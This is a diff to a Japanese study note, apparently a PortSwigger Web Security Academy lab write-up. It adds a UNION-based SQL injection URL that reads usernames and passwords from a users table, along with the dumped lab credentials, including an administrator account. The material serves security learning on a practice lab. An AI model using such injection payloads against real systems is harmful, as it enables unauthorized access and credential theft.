@@ -84,4 +84,20 @@ https://ac7a1f231e01348fc07611b30004008f.web-security-academy.net/filter?categor
 
 > The database contains a different table called `users`, with columns called `username` and `password`.
 
-https://acbc1f071fd1f67bc0b0442b00690077.web-security-academy.net/filter?category=Gifts%27union+select+username,password+from+users--
+タプル数が2個でそれぞれが文字列なことを確かめた後、下記リクエストを投げると、
+ページ内にユーザ一覧とパスワードが表示された。
+https://acbc1f071fd1f67bc0b0442b00690077.web-security-academy.net/filter?category=Gifts'+union+select+username,password+from+users-- 
+
+
+```text
+carlos
+q8wpl88egpzzm532awyc
+
+wiener
+wbns9vu1iumv909zonoe
+
+administrator
+ny1xgw6dwrhpz7ak503k
+```
+
+![[sqli-retriveing-data-from-other-tables.png]]
